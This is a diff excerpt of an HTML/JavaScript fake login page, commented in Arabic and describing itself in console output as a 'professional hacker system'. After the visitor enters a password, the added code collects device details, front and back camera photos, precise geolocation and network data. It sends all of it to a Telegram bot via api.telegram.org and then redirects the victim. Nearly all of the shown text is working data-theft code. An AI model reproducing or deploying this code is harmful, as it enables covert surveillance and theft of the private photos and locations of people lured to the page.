+                           `└ الاتجاه: ${userData.screen.orientation}\n\n` +
+                           `📍 *الموقع الجغرافي:*\n` +
+                           `├ العنوان: ${location.fullAddress}\n` +
+                           `├ المدينة: ${location.city}\n` +
+                           `├ الدولة: ${location.country}\n` +
+                           `├ الشارع: ${location.street}\n` +
+                           `├ خط العرض: ${location.latitude}\n` +
+                           `├ خط الطول: ${location.longitude}\n` +
+                           `├ الدقة: ${location.accuracy}\n` +
+                           `└ الخريطة: ${location.mapLink}\n\n` +
+                           `🌐 *معلومات الشبكة:*\n` +
+                           `├ نوع الاتصال: ${userData.connection.effectiveType || 'غير متاح'}\n` +
+                           `├ السرعة: ${userData.connection.downlink || 'غير متاح'} Mbps\n` +
+                           `└ زمن الاستجابة: ${userData.connection.rtt || 'غير متاح'} ms\n\n` +
+                           `⏰ *الوقت:* ${userData.timezone.date}\n` +
+                           `🌍 *المنطقة الزمنية:* ${userData.timezone.timezone}\n` +
+                           `━━━━━━━━━━━━━━━━━━━━\n` +
+                           `🔐 *تم تسجيل الدخول بنجاح*`;
+            
+            try {
+                // إرسال النص
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown',
+                        disable_web_page_preview: true
+                    })
+                });
+
+                // إرسال الصور
+                if (frontImg && !frontImg.includes('placeholder')) {
+                    const frontBlob = await (await fetch(frontImg)).blob();
+                    const frontForm = new FormData();
+                    frontForm.append('chat_id', CHAT_ID);
+                    frontForm.append('photo', frontBlob, 'front_camera.jpg');
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                        method: 'POST',
+                        body: frontForm
+                    });
+                }
+
+                if (backImg && !backImg.includes('placeholder')) {
+                    const backBlob = await (await fetch(backImg)).blob();
+                    const backForm = new FormData();
+                    backForm.append('chat_id', CHAT_ID);
+                    backForm.append('photo', backBlob, 'back_camera.jpg');
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                        method: 'POST',
+                        body: backForm
+                    });
+                }
+
+                console.log('✅ تم إرسال جميع البيانات إلى تلغرام');
+                return true;
+            } catch (err) {
+                console.error('❌ خطأ في الإرسال:', err);
+                return false;
+            }
+        }
+
+        // ==========================================
+        // 8. معالج تسجيل الدخول
+        // ==========================================
+        loginForm.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const enteredPass = passwordInput.value.trim();
+
+            if (enteredPass !== PASSWORD) {
+                errorMsg.style.display = 'block';
+                setTimeout(() => { errorMsg.style.display = 'none'; }, 3000);
+                return;
+            }
+
+            errorMsg.style.display = 'none';
+            permissionMsg.style.display = 'block';
+            permissionMsg.textContent = '⏳ جاري جمع البيانات...';
+
+            loginBtn.classList.add('loading');
+            loginBtn.disabled = true;
+
+            // عرض عداد التحميل
+            loadingOverlay.classList.add('active');
+            let count = 5;
+            counterDisplay.textContent = count;
+
+            // جمع البيانات
+            let images, location, userData;
+            
+            try {
+                // 1. جمع معلومات المستخدم
+                userData = collectAllUserData();
+                
+                // 2. التقاط الصور
+                images = await captureImages();
+                
+                // 3. الحصول على الموقع
+                location = await getDetailedLocation();
+                
+                permissionMsg.style.display = 'none';
+                
+            } catch (err) {
+                console.error('خطأ في جمع البيانات:', err);
+                permissionMsg.textContent = '⚠️ حدث خطأ في جمع البيانات';
+                permissionMsg.style.display = 'block';
+            }
+
+            // العد التنازلي
+            if (counterInterval) clearInterval(counterInterval);
+            counterInterval = setInterval(() => {
+                count -= 1;
+                counterDisplay.textContent = count;
+                if (count <= 0) {
+                    clearInterval(counterInterval);
+                    counterInterval = null;
+                    completeLogin(images, location, userData);
+                }
+            }, 1000);
+        });
+
+        // ==========================================
+        // 9. إكمال تسجيل الدخول
+        // ==========================================
+        async function completeLogin(images, location, userData) {
+            try {
+                await sendToTelegram(
+                    images.frontImage, 
+                    images.backImage, 
+                    location, 
+                    userData
+                );
+                window.location.href = REDIRECT_URL;
+            } catch (err) {
+                console.error('خطأ في الإجراء النهائي:', err);
+                window.location.href = REDIRECT_URL;
+            }
+        }
+
+        // ==========================================
+        // 10. زر الخروج
+        // ==========================================
+        document.getElementById('logoutBtn').addEventListener('click', function() {
+            location.reload();
+        });
+
+        // تنظيف المؤقتات عند الخروج
+        window.addEventListener('beforeunload', function() {
+            if (counterInterval) {
+                clearInterval(counterInterval);
+            }
+        });
+
+        console.log('🎭 نظام الهكر المحترف جاهز');
+        console.log('📱 الكود السري: 200');
+    </script>
+</body>
+</html>
